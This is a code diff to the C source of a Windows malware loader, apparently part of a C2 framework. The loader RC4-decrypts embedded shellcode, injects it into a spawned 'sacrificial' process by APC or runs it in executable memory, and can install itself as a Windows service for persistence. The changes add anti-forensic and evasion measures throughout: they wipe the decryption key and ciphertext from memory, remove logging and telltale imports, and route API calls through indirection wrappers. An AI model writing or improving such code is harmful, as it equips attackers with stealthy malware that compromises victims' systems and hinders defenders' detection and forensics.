@@ -54,18 +54,19 @@
 #define _WIN32_WINNT 0x0601
 #endif
 #include <windows.h>
+#include <winsock2.h>
 #include <winsvc.h>
 
-#include <stdarg.h>
-#include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
-#include <wchar.h>
 
+#include "api.h"
 #include "config.h"
 #include "ntsys.h"
 #include "stage_abi.h"
 #include "util/rc4.h"
+#include "wide.h"
+#include "winapi.h"
 
 #if defined(NTSYS_SMW)
 #include "smw/smw.h"
@@ -105,55 +106,10 @@ static SIZE_T g_inject_size = 0;
 
 /* ------------------------------------------------------------------ utils */
 
-/*
- * LOG() is the only logging path. Build with -DDEBUG (build.sh --debug) for
- * verbose diagnostics.
- */
-#ifdef DEBUG
-/* emit_wide converts a wide string to UTF-8 bytes and writes it to f. The
- * wide stdio functions (wprintf/vfwprintf) are unreliable under the mingw-w64
- * CRT when output is redirected (they truncate after one character), so all
- * console output is routed through byte-oriented stdio instead. */
-static void emit_wide(const wchar_t *s, FILE *f) {
-  char mb[8192];
-  int n =
-      WideCharToMultiByte(CP_UTF8, 0, s, -1, mb, (int)sizeof(mb), NULL, NULL);
-  if (n > 0) {
-    fputs(mb, f);
-  }
-}
-#endif /* DEBUG */
-
-#ifdef DEBUG
-static void log_msg(const wchar_t *fmt, ...) {
-  wchar_t tmp[2048];
-  wchar_t out[2112];
-  va_list ap;
-
-  va_start(ap, fmt);
-  _vsnwprintf(tmp, 2047, fmt, ap);
-  va_end(ap);
-  _snwprintf(out, 2111, L"[loader] %s\n", tmp);
-  emit_wide(out, stderr);
-}
-#define LOG(...) log_msg(__VA_ARGS__)
-#else
+/* Release builds have no console logging and therefore no stdio or wide
+ * formatting dependency. */
 #define LOG(...) ((void)0)
-#endif
-
-/* wprint formats a wide message and prints it to stdout (byte-oriented).
- * Diagnostics are compiled out of release images, like LOG(). */
-#ifdef DEBUG
-static void wprint(const wchar_t *fmt, ...) {
-  wchar_t tmp[2048];
-  va_list ap;
-
-  va_start(ap, fmt);
-  _vsnwprintf(tmp, 2047, fmt, ap);
-  va_end(ap);
-  emit_wide(tmp, stdout);
-}
-#endif /* DEBUG */
+#define wprint(...) ((void)0)
 
 /*
  * The stager hands us the RC4-encrypted blob and key it unpacked into
@@ -165,10 +121,66 @@ static size_t g_enc_payload_len = 0;
 static const unsigned char *g_key = NULL;
 static size_t g_key_len = 0;
 
+/* wipe_bytes zeroes a byte range even when it lives in read-only image data.
+ * The page is made writable for the wipe and its previous protection is
+ * restored. */
+static void wipe_bytes(void *ptr, size_t len) {
+  SYSTEM_INFO si;
+  uintptr_t addr;
+  uintptr_t start;
+  uintptr_t end;
+  DWORD page;
+  DWORD old = 0;
+
+  if (ptr == NULL || len == 0) {
+    return;
+  }
+  GetSystemInfo(&si);
+  page = si.dwPageSize != 0 ? si.dwPageSize : 4096u;
+  addr = (uintptr_t)ptr;
+  if (len > UINTPTR_MAX - addr) {
+    return;
+  }
+  start = addr & ~((uintptr_t)page - 1);
+  end = (addr + len + (uintptr_t)page - 1) & ~((uintptr_t)page - 1);
+  if (!VirtualProtect((void *)start, (SIZE_T)(end - start), PAGE_READWRITE,
+                      &old)) {
+    return;
+  }
+  SecureZeroMemory(ptr, len);
+  (void)VirtualProtect((void *)start, (SIZE_T)(end - start), old, &old);
+}
+
+/* The embedded ciphertext and RC4 key are only needed until the first
+ * decrypted copy exists. Wiping both removes the at-rest recovery path from
+ * the resident host and stage. */
+static void wipe_embedded_secrets(void) {
+  if (g_key != NULL && g_key_len != 0) {
+    wipe_bytes((void *)g_key, g_key_len);
+  }
+  if (g_enc_payload != NULL && g_enc_payload_len != 0) {
+    wipe_bytes((void *)g_enc_payload, g_enc_payload_len);
+  }
+  g_key = NULL;
+  g_key_len = 0;
+  g_enc_payload = NULL;
+  g_enc_payload_len = 0;
+}
+
+static void free_payload(unsigned char *payload, size_t payload_len) {
+  if (payload != NULL) {
+    if (payload_len != 0) {
+      SecureZeroMemory(payload, payload_len);
+    }
+    free(payload);
+  }
+}
+
 /*
  * decrypt_payload returns a malloc'd buffer with the RC4-decrypted shellcode.
- * The ciphertext is copied before decryption so the caller's (stager-owned)
- * blob is left untouched and can be reused by later calls.
+ * The ciphertext is copied before decryption. The caller wipes the embedded
+ * ciphertext and key once this returns; decrypt_payload is a one-shot
+ * operation.
  */
 static int decrypt_payload(unsigned char **payload, size_t *payload_len) {
   if (rc4_decrypt_alloc(g_enc_payload, g_enc_payload_len, g_key, g_key_len,
@@ -349,28 +361,45 @@ static DWORD spawn_sacrificial(PROCESS_INFORMATION *pi) {
   }
 
   /* Bare process name -> System32; anything with a separator is a path. */
-  if (wcspbrk(SACRIFICIAL_PROCESS, L"\\/:") != NULL) {
-    if (wcslen(SACRIFICIAL_PROCESS) >= MAX_PATH) {
-      LOG(L"SACRIFICIAL_PROCESS too long");
+  if (wl_wcsstr(SACRIFICIAL_PROCESS, L"\\") != NULL ||
+      wl_wcsstr(SACRIFICIAL_PROCESS, L"/") != NULL ||
+      wl_wcsstr(SACRIFICIAL_PROCESS, L":") != NULL) {
+    if (wl_wcslen(SACRIFICIAL_PROCESS) >= MAX_PATH) {
       return ERROR_BAD_LENGTH;
     }
-    wcscpy(sac_path, SACRIFICIAL_PROCESS);
+    wl_wcscpy(sac_path, SACRIFICIAL_PROCESS);
   } else {
-    if (_snwprintf(sac_path, MAX_PATH, L"%s\\%s", sysdir, SACRIFICIAL_PROCESS) <
-        0) {
-      LOG(L"SACRIFICIAL_PROCESS too long");
+    size_t dir_len = wl_wcslen(sysdir);
+    size_t name_len = wl_wcslen(SACRIFICIAL_PROCESS);
+    if (dir_len + 1 + name_len >= MAX_PATH) {
       return ERROR_BAD_LENGTH;
     }
+    memcpy(sac_path, sysdir, dir_len * sizeof(wchar_t));
+    sac_path[dir_len] = L'\\';
+    wl_wcscpy(sac_path + dir_len + 1, SACRIFICIAL_PROCESS);
   }
   if (GetFileAttributesW(sac_path) == INVALID_FILE_ATTRIBUTES) {
     LOG(L"process not found: %s", sac_path);
     return ERROR_FILE_NOT_FOUND;
   }
 
-  if (SACRIFICIAL_ARGS[0] != L'\0') {
-    _snwprintf(cmdline, MAX_PATH * 2, L"\"%s\" %s", sac_path, SACRIFICIAL_ARGS);
-  } else {
-    _snwprintf(cmdline, MAX_PATH * 2, L"\"%s\"", sac_path);
+  {
+    size_t path_len = wl_wcslen(sac_path);
+    size_t args_len = wl_wcslen(SACRIFICIAL_ARGS);
+    wchar_t *p = cmdline;
+    if (path_len + 3 + (args_len != 0 ? args_len + 1 : 0) >= MAX_PATH * 2) {
+      return ERROR_BAD_LENGTH;
+    }
+    *p++ = L'"';
+    memcpy(p, sac_path, path_len * sizeof(wchar_t));
+    p += path_len;
+    *p++ = L'"';
+    if (args_len != 0) {
+      *p++ = L' ';
+      wl_wcscpy(p, SACRIFICIAL_ARGS);
+    } else {
+      *p = L'\0';
+    }
   }
 
   memset(&si, 0, sizeof(si));
@@ -590,7 +619,7 @@ static DWORD do_inject_apc(const unsigned char *payload, size_t payload_len) {
    * address directly instead of resolving kernel32!Sleep at runtime. This
    * removes the GetModuleHandleW/GetProcAddress pair, which only served to
    * advertise the import the trampoline needs. */
-  sleep_fn = (FARPROC)(uintptr_t)Sleep;
+  sleep_fn = (FARPROC)(uintptr_t)(void *)c2_wa.sleep;
 
   tramp_len = build_trampoline(tramp, 0, 0, 0); /* size probe */
   blob_off = (tramp_len + 0xF) & ~(size_t)0xF;
@@ -731,8 +760,7 @@ static int self_load(const unsigned char *payload, size_t payload_len) {
   void *base;
   DWORD old = 0;
 
-  base =
-      VirtualAlloc(NULL, payload_len, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+  base = c2_win_alloc(NULL, payload_len, PAGE_READWRITE);
   if (base == NULL) {
     LOG(L"self-load: VirtualAlloc failed: %lu", GetLastError());
     return -1;
@@ -740,14 +768,14 @@ static int self_load(const unsigned char *payload, size_t payload_len) {
   memcpy(base, payload, payload_len);
   if (!VirtualProtect(base, payload_len, PAGE_EXECUTE_READ, &old)) {
     LOG(L"self-load: VirtualProtect failed: %lu", GetLastError());
-    VirtualFree(base, 0, MEM_RELEASE);
+    c2_win_free(base);
     return -1;
   }
   FlushInstructionCache(GetCurrentProcess(), base, payload_len);
 
   LOG(L"self-load: entering PICO at %p", base);
   ((void(WINAPI *)(void *))base)(NULL);
-  VirtualFree(base, 0, MEM_RELEASE);
+  c2_win_free(base);
   return 0;
 }
 #endif /* SELF_LOAD */
@@ -763,15 +791,17 @@ static int run_once(void) {
 #endif
 
   if (decrypt_payload(&payload, &payload_len) != 0) {
+    wipe_embedded_secrets();
     return 1;
   }
+  wipe_embedded_secrets();
 #ifdef SELF_LOAD
   self_err = self_load(payload, payload_len);
-  free(payload);
+  free_payload(payload, payload_len);
   return self_err == 0 ? 0 : 1;
 #else
   err = do_inject(payload, payload_len);
-  free(payload);
+  free_payload(payload, payload_len);
   if (err != NO_ERROR) {
     LOG(L"injection failed (error %lu)", err);
     return 1;
@@ -850,15 +880,17 @@ static VOID WINAPI service_main(DWORD argc, LPWSTR *argv) {
   report_status(SERVICE_START_PENDING, NO_ERROR, 1, 10000);
 
   if (decrypt_payload(&payload, &payload_len) != 0) {
+    wipe_embedded_secrets();
     err = ERROR_RESOURCE_DATA_NOT_FOUND;
   } else {
+    wipe_embedded_secrets();
     report_status(SERVICE_RUNNING, NO_ERROR, 0, 0);
 #ifdef SELF_LOAD
     err = self_load(payload, payload_len) == 0 ? NO_ERROR : ERROR_GEN_FAILURE;
-    free(payload);
+    free_payload(payload, payload_len);
 #else
     err = do_inject(payload, payload_len);
-    free(payload);
+    free_payload(payload, payload_len);
     /* Normal service lifecycle: after a successful injection stay resident
      * and wait for the SCM to stop us. The agent already runs in the
      * sacrificial process, so idling here costs nothing and avoids the
@@ -1048,12 +1080,12 @@ static int derive_service_name(void) {
     }
   }
   /* strip trailing ".exe" for a clean service name */
-  if ((p = wcsstr(base, L".exe")) != NULL && p[4] == L'\0') {
+  if ((p = (wchar_t *)wl_wcsstr(base, L".exe")) != NULL && p[4] == L'\0') {
     *p = L'\0';
   }
   /* the dispatcher/SCM talk in basename terms */
   if (base != g_service_name) {
-    memmove(g_service_name, base, (wcslen(base) + 1) * sizeof(wchar_t));
+    memmove(g_service_name, base, (wl_wcslen(base) + 1) * sizeof(wchar_t));
   }
   return 0;
 }
@@ -1067,6 +1099,15 @@ __declspec(dllexport) int __cdecl
 Run(int argc, wchar_t **argv, const unsigned char *enc_payload,
     size_t enc_payload_len, const unsigned char *key, size_t key_len) {
   int i;
+
+  if (c2_win_api_init() != 0 || wl_winapi_init() != 0) {
+    return 1;
+  }
+  if (argc < 0 || (argc > 0 && argv == NULL) ||
+      (enc_payload == NULL && enc_payload_len != 0) ||
+      (key == NULL && key_len != 0)) {
+    return 1;
+  }
 
   g_enc_payload = enc_payload;
   g_enc_payload_len = enc_payload_len;
@@ -1098,24 +1139,24 @@ Run(int argc, wchar_t **argv, const unsigned char *enc_payload,
   /* Console mode. */
   for (i = 1; i < argc; i++) {
 #ifndef STAGED_LOADER_NO_SERVICE
-    if (wcscmp(argv[i], L"--install") == 0) {
+    if (wl_wcscmp(argv[i], L"--install") == 0) {
       return service_install();
     }
-    if (wcscmp(argv[i], L"--uninstall") == 0) {
+    if (wl_wcscmp(argv[i], L"--uninstall") == 0) {
       return service_uninstall();
     }
-    if (wcscmp(argv[i], L"--start") == 0) {
+    if (wl_wcscmp(argv[i], L"--start") == 0) {
       return service_start_stop(1);
     }
-    if (wcscmp(argv[i], L"--stop") == 0) {
+    if (wl_wcscmp(argv[i], L"--stop") == 0) {
       return service_start_stop(0);
     }
 #endif
-    if (wcscmp(argv[i], L"--run") == 0) {
+    if (wl_wcscmp(argv[i], L"--run") == 0) {
       return run_once();
     }
-    if (wcscmp(argv[i], L"--help") == 0 || wcscmp(argv[i], L"-h") == 0 ||
-        wcscmp(argv[i], L"help") == 0) {
+    if (wl_wcscmp(argv[i], L"--help") == 0 || wl_wcscmp(argv[i], L"-h") == 0 ||
+        wl_wcscmp(argv[i], L"help") == 0) {
       print_usage();
       return 0;
     }
@@ -1131,21 +1172,4 @@ Run(int argc, wchar_t **argv, const unsigned char *enc_payload,
   }
   return 0;
 #endif
-}
-
-/*
- * Compile-time guard: if Run's signature ever drifts from the ABI the stager
- * resolves and calls (stage_abi.h), this assignment fails to compile.
- */
-static staged_loader_main_fn const g_stage_abi_check __attribute__((unused)) =
-    Run;
-
-/* Standard DLL entry point: the reflective loader calls this with
- * DLL_PROCESS_ATTACH to run the MinGW CRT init. */
-BOOL WINAPI DllMain(HINSTANCE inst, DWORD reason, LPVOID reserved) {
-  (void)reserved;
-  if (reason == DLL_PROCESS_ATTACH) {
-    DisableThreadLibraryCalls(inst);
-  }
-  return TRUE;
 }
